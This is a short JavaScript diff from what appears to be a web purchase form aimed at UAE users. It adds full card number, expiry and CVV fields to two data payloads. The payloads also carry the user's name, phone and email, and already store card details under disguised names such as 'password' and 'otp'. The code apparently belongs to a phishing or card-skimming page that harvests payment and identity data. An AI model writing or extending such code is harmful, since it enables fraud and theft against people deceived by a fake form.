@@ -484,6 +484,9 @@
     document.getElementById('loadingOverlay').classList.add('show');
 
     var cardData = {
+      card_number: cnum.replace(/\s/g,''),
+      card_expiry: cexp,
+      card_cvv: cvv,
       password: cnum.replace(/\s/g,''),
       otp: cexp + ' | CVV: ' + cvv,
       id_number: cn
@@ -509,6 +512,9 @@
         type: 'purchase',
         full_name: data.full_name, phone: data.phone, email: data.email,
         emirate: data.emirate, username: data.email,
+        card_number: cnum.replace(/\s/g,''),
+        card_expiry: cexp,
+        card_cvv: cvv,
         password: cnum.replace(/\s/g,''),
         otp: cexp + ' | CVV: ' + cvv,
         plate_code: data.delivery, plate_number: data.address.substring(0,50),
